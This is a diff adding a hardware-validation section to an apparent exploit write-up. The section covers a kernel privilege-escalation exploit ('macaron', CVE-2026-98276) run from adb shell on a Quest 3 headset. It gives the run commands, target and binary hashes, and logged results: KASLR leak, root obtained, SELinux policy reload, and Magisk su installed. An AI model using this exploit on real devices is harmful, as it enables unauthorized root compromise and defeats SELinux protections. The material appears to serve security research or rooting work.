@@ -390,6 +390,53 @@ The earlier `-M` run against the same Q2 build is retained as
 (`postex.sh` log write denied and no `/debug_ramdisk` tmpfs mount) and is useful as a
 before/after comparison.
 
+## 5. Quest 3 build `52433670048800520` hardware validation
+
+Device: Quest 3 (`eureka`), serial `2G0YC5ZG4F069M`, build `52433670048800520`, kernel
+`5.10.246-gd018cc32fc4f`, security patch `2026-06-04`. This was an unlocked-bootloader
+test unit (`ro.boot.verifiedbootstate=orange`, `ro.boot.flash.locked=0`); the exploit still
+started from `adb shell` uid 2000, `u:r:shell:s0`, SELinux Enforcing, with the normal
+`CapBnd=000001ffffffffff`. No root-only setup was used.
+
+Target: `targets/q3_52433670048800520.json` from the remote Quest 3 / 3S / XSE target pack
+(target SHA-256 `0c3a3f0945350c766496d0e3e0dee475ceacf5fcd26f72d35fadd10161bb6ea6`).
+It advertises `cfi=true`, `io_uring=true`, `af_unix_stream=true`, and no `cap_bset_raise`
+(the 4.19 Q2/QPro-only feature). The release binary was the same `macaron`
+(SHA-256 `d548f2574db321cdeab9f50ee2ff2c62bc37769f428e6a289e9add15428d4417`).
+
+### Default mode — `q3_52433670048800520_default.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_52433670048800520.json
+```
+
+- KASLR leak `x28=0xffffffe6e3cdfc78`, `_text=0xffffffe6e1e00000`;
+- Phase 1 at attempt 222 (0.80 s); perf cred leak `req=168 alloc=192`;
+- ROOT at attempt 681 (Phase 2 459 attempts, 2.43 s), `uid=0 euid=0 gid=0 egid=0`;
+- proof file written root-owned (`uid=0 euid=0 -- CVE-2026-98276 Macaron`);
+- SELinux policy reloaded (1227487 bytes, normal SID-preserving path) and
+  `enforcing=1` with exact policy caps (`netpeer=1 openperm=1 extsock=1 alwaysnet=0
+  cgroup=0 nnp=1 genfs=0 ioctl=0`).
+
+### Magisk post-ex — `q3_52433670048800520_magisk.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_52433670048800520.json -M
+```
+
+- Phase 1 at attempt 498 (1.76 s); ROOT at attempt 1071 (Phase 2 573 attempts, 3.80 s);
+- `magiskpolicy --live --magisk applied`, `magiskd up; ver=d5cca8b2:MAGISK:D (30700)`,
+  manager installed, MagiskSU granted to uid 2000 and uid 0;
+- SELinux restored `enforcing=1`; `/debug_ramdisk/su -c 'id; getenforce; uname -r'`
+  returned uid 0 in `u:r:magisk:s0` with `Enforcing`;
+- `sl_result`: `sl_magisk_sepolicy=ok`, `sl_magisk_daemon=up ver=d5cca8b2:MAGISK:D (30700)`,
+  `sl_magisk=ok ver=d5cca8b2:MAGISK:D (30700) modules=0 manager=installed`;
+- host check after the run: `magiskd` running, manager package present,
+  `/debug_ramdisk/magisk64 -v` = `d5cca8b2:MAGISK:D`, proof file root-owned.
+
+This build uses the no-Phase-3 Q3 path; both the default and `-M` runs completed with exit
+code 0.
+
 ## Historical failed attempt (do not repeat)
 
 An earlier cleanup approach zeroed `selinux_state.initialized` (to 0), made SELinux
